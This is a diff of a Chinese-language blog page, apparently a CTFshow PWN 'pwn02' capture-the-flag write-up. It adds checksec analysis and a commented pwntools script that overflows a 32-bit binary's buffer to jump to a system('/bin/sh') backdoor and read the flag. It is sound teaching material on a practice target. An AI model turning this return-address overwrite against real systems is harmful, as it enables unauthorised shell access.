@@ -94,7 +94,7 @@
 <meta property="og:locale" content="zh_CN">
 <meta property="og:image" content="https://epicdemise1.github.io/images/redefine-og.webp">
 <meta property="article:published_time" content="2026-12-13T06:23:59.000Z">
-<meta property="article:modified_time" content="2026-12-13T06:29:18.318Z">
+<meta property="article:modified_time" content="2026-12-14T04:38:28.645Z">
 <meta property="article:author" content="Demise">
 <meta property="article:tag" content="CTF&#x2F;PWN">
 <meta name="twitter:card" content="summary">
@@ -566,7 +566,7 @@
         <div class="label text-third-text-color text-sm">分类</div>
     </a>
     <a class="item tag-count-item flex flex-col justify-center items-center w-20" href="/archives">
-        <div class="number text-2xl sm:text-xl text-second-text-color font-semibold">9</div>
+        <div class="number text-2xl sm:text-xl text-second-text-color font-semibold">10</div>
         <div class="label text-third-text-color text-sm">文章</div>
     </a>
 </div>
@@ -621,8 +621,8 @@
     
         <span class="article-date article-meta-item">
             <i class="fa-regular fa-wrench"></i>&nbsp;
-            <span class="desktop">2026-12-13 14:29:18</span>
-            <span class="mobile">2026-12-13 14:29:18</span>
+            <span class="desktop">2026-12-14 12:38:28</span>
+            <span class="mobile">2026-12-14 12:38:28</span>
             <span class="hover-info">更新</span>
         </span>
     
@@ -680,12 +680,12 @@
     
     
         <span class="article-wordcount article-meta-item">
-            <i class="fa-regular fa-typewriter"></i>&nbsp;<span>889 字</span>
+            <i class="fa-regular fa-typewriter"></i>&nbsp;<span>1.3k 字</span>
         </span>
     
     
         <span class="article-min2read article-meta-item">
-            <i class="fa-regular fa-clock"></i>&nbsp;<span>3 分钟</span>
+            <i class="fa-regular fa-clock"></i>&nbsp;<span>5 分钟</span>
         </span>
     
     
@@ -704,8 +704,14 @@
 
 
 		<div class="article-content markdown-body px-2 sm:px-6 md:px-8 pb-8">
-			<h2 id="查看文件类型"><a href="#查看文件类型" class="headerlink" title="查看文件类型"></a>查看文件类型</h2><div class="code-container" data-rel="Shell"><figure class="iseeu highlight shell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">file ./stack</span><br><span class="line">./stack: ELF 32-bit LSB executable, Intel i386, version 1 (SYSV), dynamically linked, interpreter /lib/ld-linux.so.2, for GNU/Linux 2.6.32, BuildID[sha1]=d51fd1e5dbc8bde0ebef57a961f37ee41fab2de8, not stripped</span><br></pre></td></tr></table></figure></div>
+			<h2 id="查看文件"><a href="#查看文件" class="headerlink" title="查看文件"></a>查看文件</h2><div class="code-container" data-rel="Shell"><figure class="iseeu highlight shell"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br></pre></td><td class="code"><pre><span class="line">file ./stack</span><br><span class="line"></span><br><span class="line">./stack: ELF 32-bit LSB executable, Intel i386, version 1 (SYSV), dynamically linked, interpreter /lib/ld-linux.so.2, for GNU/Linux 2.6.32, BuildID[sha1]=d51fd1e5dbc8bde0ebef57a961f37ee41fab2de8, not stripped</span><br><span class="line"></span><br><span class="line">checksec --file=./stack</span><br><span class="line"></span><br><span class="line">RELRO           STACK CANARY      NX            PIE             RPATH      RUNPATH      Symbols         FORTIFY Fortified       Fortifiable     FILE</span><br><span class="line">Partial RELRO   No canary found   NX enabled    No PIE          No RPATH   No RUNPATH   76 Symbols        No    0      1./stack</span><br></pre></td></tr></table></figure></div>
 
+<ul>
+<li><strong>Partial RELRO</strong>：部分重定位保护，GOT 表仍然可写，可以考虑 GOT 劫持</li>
+<li><strong>No canary found</strong>：无栈保护，直接栈溢出就可以覆盖返回地址</li>
+<li><strong>NX enabled</strong>：栈不可执行，不能把 shellcode 放栈上直接跑，要用 ROP</li>
+<li><strong>No PIE</strong>：程序基址固定，函数、gadget 地址写死，非常好打</li>
+</ul>
 <h2 id="DIE查壳"><a href="#DIE查壳" class="headerlink" title="DIE查壳"></a>DIE查壳</h2><img  
                      lazyload
                      src="/images/loading.svg"
@@ -726,7 +732,7 @@
 <div class="code-container" data-rel="C"><figure class="iseeu highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line"><span class="type">int</span> <span class="title function_">stack</span><span class="params">()</span></span><br><span class="line">&#123;</span><br><span class="line">  <span class="keyword">return</span> system(<span class="string">&quot;/bin/sh&quot;</span>);</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure></div>
 
 <ul>
-<li><code>pwnme</code>：漏洞</li>
+<li><code>pwnme</code>：漏洞函数</li>
 </ul>
 <div class="code-container" data-rel="C"><figure class="iseeu highlight c"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br></pre></td><td class="code"><pre><span class="line"><span class="type">int</span> <span class="title function_">pwnme</span><span class="params">()</span></span><br><span class="line">&#123;</span><br><span class="line">  <span class="type">char</span> s; <span class="comment">// [esp+Fh] [ebp-9h]</span></span><br><span class="line"></span><br><span class="line">  fgets(&amp;s, <span class="number">50</span>, <span class="built_in">stdin</span>); <span class="comment">// 读取50字节</span></span><br><span class="line">  <span class="keyword">return</span> <span class="number">0</span>;</span><br><span class="line">&#125;</span><br></pre></td></tr></table></figure></div>
 
@@ -752,7 +758,7 @@
 <li><code>ret</code>：从栈弹出返回地址，跳过去执行。</li>
 </ol>
 <p>如果提前把返回地址改成 <code>stack()</code> 的地址，<code>ret</code> 的时候就不回到 <code>main</code>，而去跑后门函数拿 shell。</p>
-<h3 id="stack函数"><a href="#stack函数" class="headerlink" title="stack函数"></a><code>stack</code>函数</h3><p>该函数是后面函数，用于获取shell</p>
+<h3 id="stack函数"><a href="#stack函数" class="headerlink" title="stack函数"></a><code>stack</code>函数</h3><p>该函数是后门函数，用于获取shell</p>
 <p>需要这个函数的地址，来使<code>pwnme</code>函数返回到该函数，获取shell</p>
 <p>通过IDA可以直接读取<code>stack</code>函数的地址为：<code>0x0804850F</code></p>
 <h3 id="构造payload"><a href="#构造payload" class="headerlink" title="构造payload"></a>构造payload</h3><h4 id="1-写入字节"><a href="#1-写入字节" class="headerlink" title="1. 写入字节"></a>1. 写入字节</h4><p><code>&amp;s</code>需要写入13字节数据才能实现返回<code>stack</code>的地址，13 字节会覆盖：<code>s(1B)</code> + <code>空隙 (8B)</code> + <code>saved ebp (4B)</code>。</p>
@@ -777,7 +783,7 @@
 <li><code>ret</code>：<code>pop eip</code>，把栈上此时 <code>esp</code> 指向的值（就是我们写的 <code>0x0804850F</code>）送给指令指针 <code>eip</code></li>
 </ul>
 <p>CPU 接下来就去执行 <code>stack</code> 函数，执行 <code>system(&quot;/bin/sh&quot;)</code>，拿到 shell。</p>
-<h2 id="解题脚本"><a href="#解题脚本" class="headerlink" title="解题脚本"></a>解题脚本</h2><div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">from</span> pwn <span class="keyword">import</span> *</span><br><span class="line"></span><br><span class="line">context.log_level = <span class="string">&quot;debug&quot;</span></span><br><span class="line"></span><br><span class="line">r = remote(<span class="string">&quot;pwn.challenge.ctf.show&quot;</span>, <span class="number">28265</span>)</span><br><span class="line"></span><br><span class="line">stack_addr = <span class="number">0x0804850F</span></span><br><span class="line">payload = <span class="string">b&quot;A&quot;</span> * <span class="number">13</span> + p32(stack_addr)</span><br><span class="line"></span><br><span class="line">r.recvuntil(<span class="string">&quot;32bits\n&quot;</span>)</span><br><span class="line">r.sendline(payload)</span><br><span class="line">r.sendline(<span class="string">b&quot;cat flag&quot;</span>)  <span class="comment"># 自动获取flag</span></span><br><span class="line"><span class="built_in">print</span>(r.recvuntil(<span class="string">&quot;&#125;&quot;</span>).decode())</span><br><span class="line">r.close()</span><br><span class="line"><span class="comment"># r.interactive() 交互模式获取flag</span></span><br></pre></td></tr></table></figure></div>
+<h2 id="解题脚本"><a href="#解题脚本" class="headerlink" title="解题脚本"></a>解题脚本</h2><div class="code-container" data-rel="Python"><figure class="iseeu highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br></pre></td><td class="code"><pre><span class="line"><span class="keyword">from</span> pwn <span class="keyword">import</span> *</span><br><span class="line"></span><br><span class="line"><span class="comment"># 开启 debug 日志，打印收发的原始数据，方便调试看 payload 有没有发对、服务器返回了什么</span></span><br><span class="line">context.log_level = <span class="string">&quot;debug&quot;</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 连接远程靶机，域名 pwn.challenge.ctf.show，端口 28265</span></span><br><span class="line">r = remote(<span class="string">&quot;pwn.challenge.ctf.show&quot;</span>, <span class="number">28265</span>)</span><br><span class="line"></span><br><span class="line"><span class="comment"># stack_addr 是程序里写好的后门函数地址，这个函数执行后直接给 shell</span></span><br><span class="line">stack_addr = <span class="number">0x0804850F</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 构造溢出 payload</span></span><br><span class="line"><span class="comment"># b&quot;A&quot; * 13：填充缓冲区，凑到返回地址的偏移，把前面栈填满</span></span><br><span class="line"><span class="comment"># p32(stack_addr)：32 位小端打包后门函数地址，覆盖栈上的返回地址</span></span><br><span class="line"><span class="comment"># 函数返回的时候，就不回到原来地方，而是跳去这个后门函数拿 shell</span></span><br><span class="line">payload = <span class="string">b&quot;A&quot;</span> * <span class="number">13</span> + p32(stack_addr)</span><br><span class="line"></span><br><span class="line"><span class="comment"># 持续接收服务器输出，直到读到字符串 &quot;32bits\n&quot;，之后停止接收，准备发 payload</span></span><br><span class="line"><span class="comment"># 目的：跳过前面的提示文字，保证 payload 发给正确的输入位置，不会被前面输出干扰</span></span><br><span class="line">r.recvuntil(<span class="string">b&quot;32bits\n&quot;</span>)</span><br><span class="line"></span><br><span class="line"><span class="comment"># 发送 payload，触发栈溢出，劫持返回地址跳后门，拿到 shell</span></span><br><span class="line">r.sendline(payload)</span><br><span class="line"></span><br><span class="line"><span class="comment"># 拿到 shell 之后，直接执行 cat flag 命令读取 flag 文件</span></span><br><span class="line">r.sendline(<span class="string">b&quot;cat flag&quot;</span>)</span><br><span class="line"></span><br><span class="line"><span class="comment"># 持续接收回显，直到遇到 &#125;（flag 结尾一般是 &#125;），转成字符串打印出来</span></span><br><span class="line"><span class="built_in">print</span>(r.recvuntil(<span class="string">&quot;&#125;&quot;</span>).decode())</span><br><span class="line"></span><br><span class="line"><span class="comment"># 关闭和服务器的连接</span></span><br><span class="line">r.close()</span><br><span class="line"></span><br><span class="line"><span class="comment"># r.interactive()</span></span><br><span class="line"><span class="comment"># 如果打开这句，就会把 shell 交给你手动交互，可以自己输入 ls、cat flag 等命令</span></span><br></pre></td></tr></table></figure></div>
 
 <p>获得flag：<code>ctfshow&#123;2374bed3-9dff-41b1-967b-f00b2d6844aa&#125;</code></p>
 
@@ -794,7 +800,7 @@
         
             <li>
                 <strong>更新于
-                    :</strong> 2026-12-13 14:29:18
+                    :</strong> 2026-12-14 12:38:28
             </li>
         
         <li>
@@ -831,6 +837,18 @@
 		
 		<div class="article-nav my-8 flex justify-between items-center px-2 sm:px-6 md:px-8">
 			
+			<div class="article-prev border-border-color shadow-redefine-flat shadow-shadow-color-2 rounded-medium px-4 py-2 hover:shadow-redefine-flat-hover hover:shadow-shadow-color-2">
+				<a class="prev" rel="prev" href="/2026/12/14/CTFshow-PWN-pwn03/">
+					<span class="left arrow-icon flex justify-center items-center">
+						<i class="fa-solid fa-chevron-left"></i>
+					</span>
+					<span class="title flex justify-center items-center">
+						<span class="post-nav-title-item truncate max-w-48">CTFshow-PWN-pwn03 WP</span>
+						<span class="post-nav-item">上一篇</span>
+					</span>
+				</a>
+			</div>
+			
 			
 			<div class="article-next border-border-color shadow-redefine-flat shadow-shadow-color-2 rounded-medium px-4 py-2 hover:shadow-redefine-flat-hover hover:shadow-shadow-color-2">
 				<a class="next" rel="next" href="/2026/12/13/CTFshow-PWN-PWN%E7%AD%BE%E5%88%B0%E9%A2%98/">
@@ -857,7 +875,7 @@
 	<div class="post-toc">
 		<div class="toc-title">目录</div>
 		<div class="page-title">CTFshow-PWN-pwn02 WP</div>
-		<ol class="nav"><li class="nav-item nav-level-2"><a class="nav-link" href="#%E6%9F%A5%E7%9C%8B%E6%96%87%E4%BB%B6%E7%B1%BB%E5%9E%8B"><span class="nav-text">查看文件类型</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#DIE%E6%9F%A5%E5%A3%B3"><span class="nav-text">DIE查壳</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#IDA%E9%80%86%E5%90%91"><span class="nav-text">IDA逆向</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#%E5%88%86%E6%9E%90"><span class="nav-text">分析</span></a><ol class="nav-child"><li class="nav-item nav-level-3"><a class="nav-link" href="#pwnme%E5%87%BD%E6%95%B0"><span class="nav-text">pwnme函数</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#stack%E5%87%BD%E6%95%B0"><span class="nav-text">stack函数</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#%E6%9E%84%E9%80%A0payload"><span class="nav-text">构造payload</span></a></li></ol></li><li class="nav-item nav-level-2"><a class="nav-link" href="#%E8%A7%A3%E9%A2%98%E8%84%9A%E6%9C%AC"><span class="nav-text">解题脚本</span></a></li></ol>
+		<ol class="nav"><li class="nav-item nav-level-2"><a class="nav-link" href="#%E6%9F%A5%E7%9C%8B%E6%96%87%E4%BB%B6"><span class="nav-text">查看文件</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#DIE%E6%9F%A5%E5%A3%B3"><span class="nav-text">DIE查壳</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#IDA%E9%80%86%E5%90%91"><span class="nav-text">IDA逆向</span></a></li><li class="nav-item nav-level-2"><a class="nav-link" href="#%E5%88%86%E6%9E%90"><span class="nav-text">分析</span></a><ol class="nav-child"><li class="nav-item nav-level-3"><a class="nav-link" href="#pwnme%E5%87%BD%E6%95%B0"><span class="nav-text">pwnme函数</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#stack%E5%87%BD%E6%95%B0"><span class="nav-text">stack函数</span></a></li><li class="nav-item nav-level-3"><a class="nav-link" href="#%E6%9E%84%E9%80%A0payload"><span class="nav-text">构造payload</span></a></li></ol></li><li class="nav-item nav-level-2"><a class="nav-link" href="#%E8%A7%A3%E9%A2%98%E8%84%9A%E6%9C%AC"><span class="nav-text">解题脚本</span></a></li></ol>
 
 	</div>
 </div>
@@ -887,11 +905,11 @@
                 
                 <p class="post-count space-x-0.5">
                     <span>
-                        共撰写了 9 篇文章
+                        共撰写了 10 篇文章
                     </span>
                     
                         <span>
-                            共 8k 字
+                            共 9.7k 字
                         </span>
                     
                 </p>
